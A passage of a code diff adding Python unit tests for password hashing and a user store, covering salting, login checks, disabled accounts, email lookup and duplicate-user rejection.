+              self.assertTrue(verify_password("correct horse", stored))
+              self.assertFalse(verify_password("wrong", stored))
+
+          def test_salted(self):
+              self.assertNotEqual(hash_password("same"), hash_password("same"))
+
+
+      class UserStoreTest(unittest.TestCase):
+          def setUp(self):
+              self.tmp = tempfile.TemporaryDirectory()
+              self.users = UserStore(Path(self.tmp.name))
+
+          def tearDown(self):
+              self.tmp.cleanup()
+
+          def test_add_and_login(self):
+              self.users.add("Ana@example.com", "pw-1")
+              self.assertTrue(self.users.check_login("ana@example.com", "pw-1"))
+              self.assertFalse(self.users.check_login("ana@example.com", "pw-2"))
+
+          def test_disabled_cannot_login(self):
+              self.users.add("bo@example.com", "pw")
+              self.users.set_active("bo@example.com", False)
+              self.assertFalse(self.users.check_login("bo@example.com", "pw"))
+
+          def test_members_view(self):
+              self.users.add("ed@example.com", "pw", admin=True)
+              self.assertEqual(list_members(self.users), [Member("ed@example.com", True, True)])
+
+          def test_find_by_email(self):
+              self.users.add("dee@example.com", "pw", admin=True)
+              self.assertTrue(self.users.find_by_email(" DEE@example.com")["admin"])
+              self.assertIsNone(self.users.find_by_email("nobody@example.com"))
+
+          def test_duplicate(self):
+              self.users.add("cy@example.com", "pw")
+              with self.assertRaises(ValueError):
+                  self.users.add(" CY@example.com", "pw")
+
+
+      if __name__ == "__main__":
+          unittest.main()
